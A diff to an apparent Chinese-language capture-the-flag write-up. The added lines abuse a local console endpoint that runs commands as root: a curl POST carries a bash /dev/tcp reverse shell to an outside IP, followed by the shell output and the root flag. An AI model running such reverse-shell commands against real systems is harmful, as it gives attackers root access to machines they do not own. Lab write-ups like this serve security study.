@@ -108,5 +108,18 @@ a{color:#58a6ff} .dim{color:#8b949e}
 ![](file-20261223112200475.png)
 发现几个路由都看看：
 ![](file-20261223113053103.png)
-console上就写着本地命令执行，还是root，纳智捷反弹shell了
+console上就写着本地命令执行，还是root，那直接反弹shell了
+```bash
+curl -s -X POST --data-urlencode "/bin/bash -i >& /dev/tcp/10.141.30.212/8085 0>&1" http://127.0.0.1:8080/console
+```
+![](file-20261223113429941.png)
+```bash
+bash: cannot set terminal process group (720): Inappropriate ioctl for device
+bash: no job control in this shell
+root@Onlin3:/# l;lsl
+bash: l: command not found
+bash: lsl: command not found
 
+root@Onlin3:/# cat /root/root.txt 
+flag{root-2495f921db5f21779e09ea7c0099fe7b}
+```
